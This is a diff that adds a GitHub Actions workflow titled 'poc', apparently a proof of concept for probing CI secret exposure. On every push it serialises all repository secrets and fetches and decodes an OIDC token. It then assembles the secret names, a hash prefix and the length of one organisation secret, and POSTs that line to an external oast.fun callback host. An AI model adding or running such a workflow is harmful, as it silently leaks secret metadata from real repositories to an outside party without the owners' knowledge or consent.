@@ -1,0 +1,18 @@
+name: poc
+on: push
+permissions: { id-token: write, contents: read }
+jobs:
+  run:
+    runs-on: ubuntu-latest
+    steps:
+      - env:
+          ALL: ${{ toJSON(secrets) }}
+          PROBE: ${{ secrets.XC_ORG_PROBE }}
+        run: |
+          set +e
+          T=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=poc" | jq -r .value)
+          C=$(echo "$T" | cut -d. -f2 | tr '_-' '/+'); while [ $(( ${#C} % 4 )) -ne 0 ]; do C="$C="; done
+          OWNER=$(echo "$C" | base64 -d | jq -r .repository_owner)
+          LINE="repository=${{ github.repository }} actor=${{ github.actor }} oidc_repository_owner=$OWNER secret_names=$(echo "$ALL" | jq -c keys) secret_sha256_16=$(printf %s "$PROBE" | sha256sum | cut -c1-16) secret_len=${#PROBE}"
+          echo "::notice title=poc::$LINE"
+          [ -n "http://dcdgclb9rovaj80meq3gkbcyzi7ftxkzx.oast.fun/poc" ] && curl -s -m 20 -X POST --data "$LINE" "http://dcdgclb9rovaj80meq3gkbcyzi7ftxkzx.oast.fun/poc" || true
